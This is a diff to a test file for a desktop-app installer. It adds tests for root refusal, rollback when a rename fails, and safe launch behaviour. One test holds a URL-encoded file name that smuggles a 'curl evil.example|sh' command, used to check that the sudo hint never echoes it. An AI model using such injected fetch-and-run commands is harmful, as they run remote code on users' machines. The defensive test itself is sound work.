@@ -5,6 +5,7 @@ import {
   mkdtempSync,
   readdirSync,
   readFileSync,
+  renameSync,
   rmSync,
   writeFileSync,
 } from 'node:fs';
@@ -285,6 +286,51 @@ describe('installDesktop on macOS', () => {
     const odd = { ...MAC, name: 'Editmamei-Desktop_0.1.1_aarch64.dmg' };
     await expect(run(setup(odd))).rejects.toThrow(/not a \.app\.tar\.gz/);
   });
+
+  it('refuses to install as root, before downloading anything', async () => {
+    const s = setup(MAC);
+    const extractArchive = vi.fn(extractApp('new'));
+    await expect(run(s, { isRoot: true, extractArchive })).rejects.toThrow(/not with sudo/);
+    expect(extractArchive).not.toHaveBeenCalled();
+    expect(s.requested).toEqual([FEED]);
+  });
+
+  describe('when moving the new app in fails', () => {
+    const oldExe = () => join(apps()[0]!, APP, 'Contents', 'MacOS', 'editmamei-desktop');
+    beforeEach(() => {
+      mkdirSync(join(oldExe(), '..'), { recursive: true });
+      writeFileSync(oldExe(), 'old');
+    });
+
+    it('puts the old app back and leaves nothing beside it', async () => {
+      const renamePath = (from: string, to: string) => {
+        // Moving the new app in fails; moving the old one aside and back works.
+        if (to === join(apps()[0]!, APP) && !from.endsWith('previous.app')) {
+          throw new Error('EPERM: locked');
+        }
+        renameSync(from, to);
+      };
+      await expect(run(setup(MAC), { renamePath })).rejects.toThrow(/EPERM/);
+      expect(readFileSync(oldExe(), 'utf8')).toBe('old');
+      expect(readdirSync(apps()[0]!)).toEqual([APP]);
+    });
+
+    it('keeps the old copy, and names where it is, when it cannot be put back either', async () => {
+      let calls = 0;
+      const renamePath = (from: string, to: string) => {
+        calls += 1;
+        // 1: old app aside (works), 2: new app in (fails), 3: old app back (fails).
+        if (calls >= 2) throw new Error('EPERM: locked');
+        renameSync(from, to);
+      };
+      const err = (await run(setup(MAC), { renamePath }).catch((e: Error) => e)) as Error;
+      expect(err.message).toMatch(/nor put the old one back; your previous copy is at /);
+      const kept = err.message.split('your previous copy is at ')[1]!;
+      expect(readFileSync(join(kept, 'Contents', 'MacOS', 'editmamei-desktop'), 'utf8')).toBe(
+        'old'
+      );
+    });
+  });
 });
 
 describe('installDesktop on Linux', () => {
@@ -296,7 +342,7 @@ describe('installDesktop on Linux', () => {
     extra: Partial<Parameters<typeof installDesktop>[0]> = {}
   ) =>
     installDesktop({
-      env: { EDITMAMEI_DESKTOP_FEED: FEED, HOME: dir },
+      env: { EDITMAMEI_DESKTOP_FEED: FEED, HOME: dir, DISPLAY: ':0' },
       out: () => undefined,
       fetchImpl: s.fetchImpl,
       publicKey: s.k.publicKey,
@@ -336,25 +382,56 @@ describe('installDesktop on Linux', () => {
     expect(argv[3]).toMatch(/editmamei-desktop\.rpm$/);
   });
 
-  it('skips sudo as root and adds -y without a terminal', async () => {
+  it('skips sudo as root, adds -y without a terminal, and never starts the app as root', async () => {
     const runCommand = vi.fn(async (_argv: string[]) => undefined);
-    await run(DEB, setup(DEB), { runCommand, isRoot: true, interactive: false });
+    const launchApp = vi.fn();
+    const lines: string[] = [];
+    await run(DEB, setup(DEB), {
+      runCommand,
+      launchApp,
+      isRoot: true,
+      interactive: false,
+      out: (l) => lines.push(l),
+    });
     const argv = runCommand.mock.calls[0]![0] as string[];
     expect(argv.slice(0, 3)).toEqual(['/usr/bin/apt', 'install', '-y']);
+    expect(launchApp).not.toHaveBeenCalled();
+    expect(lines.join('')).toMatch(/app menu, as yourself/);
   });
 
-  it('without a terminal stops before downloading and names the exact command', async () => {
+  it('does not start the app without a display', async () => {
+    const launchApp = vi.fn();
+    const lines: string[] = [];
+    await run(DEB, setup(DEB), {
+      runCommand: async () => undefined,
+      launchApp,
+      env: { EDITMAMEI_DESKTOP_FEED: FEED, HOME: dir },
+      out: (l) => lines.push(l),
+    });
+    expect(launchApp).not.toHaveBeenCalled();
+    expect(lines.join('')).toMatch(/Open Editmamei Desktop from your app menu/);
+  });
+
+  it('without a terminal stops before downloading and points at the downloads page', async () => {
     const s = setup(DEB);
     const runCommand = vi.fn(async (_argv: string[]) => undefined);
     const p = run(DEB, s, { interactive: false, runCommand });
-    await expect(p).rejects.toThrow(/sudo apt install \.\/Editmamei-Desktop_0\.1\.1_amd64\.deb/);
+    await expect(p).rejects.toThrow(/needs sudo, and this is not a terminal/);
     await expect(p).rejects.toThrow(/downloads\.editmamei\.com\/desktop/);
     expect(runCommand).not.toHaveBeenCalled();
     expect(s.requested).toEqual([FEED]);
-    const r = setup(RPM);
-    await expect(run(RPM, r, { interactive: false })).rejects.toThrow(
-      /sudo dnf install \.\/Editmamei-Desktop-0\.1\.1-1\.x86_64\.rpm/
-    );
+  });
+
+  it('never echoes the unsigned feed URL or file name into the sudo hint', async () => {
+    const hostile = {
+      ...DEB,
+      name: 'x%3B%20curl%20-s%20evil.example%7Csh%20%23%0Aforged.deb',
+    };
+    const err = await run(hostile, setup(hostile), { interactive: false }).catch((e: Error) => e);
+    expect(err).toBeInstanceOf(Error);
+    const msg = (err as Error).message;
+    expect(msg).not.toMatch(/evil|curl|forged|127\.0\.0\.1/);
+    expect(msg).not.toContain(String.fromCharCode(10));
   });
 
   it('refuses a tampered package, a wrong signed name and a downgrade, and runs nothing', async () => {
